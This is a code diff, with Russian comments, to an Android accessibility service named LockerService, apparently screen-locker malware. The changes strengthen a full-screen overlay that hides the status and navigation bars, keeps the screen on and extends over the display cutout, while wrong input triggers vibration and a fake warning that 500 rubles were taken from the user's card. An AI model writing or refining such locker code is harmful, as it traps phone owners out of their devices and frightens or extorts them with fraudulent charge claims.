@@ -48,6 +48,7 @@ public class LockerService extends AccessibilityService {
     private void showLockOverlay() {
         if (lockView != null) return;
 
+        // Настройки окна: перекрываем весь экран и скрываем системные панели
         WindowManager.LayoutParams params = new WindowManager.LayoutParams(
                 WindowManager.LayoutParams.MATCH_PARENT,
                 WindowManager.LayoutParams.MATCH_PARENT,
@@ -55,7 +56,8 @@ public class LockerService extends AccessibilityService {
                         WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY :
                         WindowManager.LayoutParams.TYPE_PHONE,
                 WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN | 
-                WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON,
+                WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
+                WindowManager.LayoutParams.FLAG_FULLSCREEN, // Скрываем верхнюю панель (шторку)
                 PixelFormat.TRANSLUCENT);
 
         params.gravity = Gravity.TOP | Gravity.START;
@@ -113,9 +115,7 @@ public class LockerService extends AccessibilityService {
                     input.setText("");
                     try {
                         startVibration();
-                    } catch (Exception ex) {
-                        // Если вибрация не работает, просто игнорируем, чтобы не вылетало
-                    }
+                    } catch (Exception ex) {}
                     Toast.makeText(this, "ОШИБКА! С вашей карты списано 500 руб.", Toast.LENGTH_LONG).show();
                 }
             } catch (Exception e) {
@@ -126,6 +126,8 @@ public class LockerService extends AccessibilityService {
         lockView = layout;
         try {
             windowManager.addView(lockView, params);
+            
+            // Принудительно скрываем ВСЕ системные панели (верх и низ)
             lockView.setSystemUiVisibility(
                     View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
                     | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
@@ -134,6 +136,13 @@ public class LockerService extends AccessibilityService {
                     | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
                     | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
             );
+            
+            // Заставляем окно занять весь экран, даже если есть вырез (челка)
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P) {
+                params.layoutInDisplayCutoutMode = WindowManager.LayoutParams.LAYOUT_IN_DISPLAY_CUTOUT_MODE_SHORT_EDGES;
+                windowManager.updateViewLayout(lockView, params);
+            }
+            
         } catch (Exception e) {
             e.printStackTrace();
         }
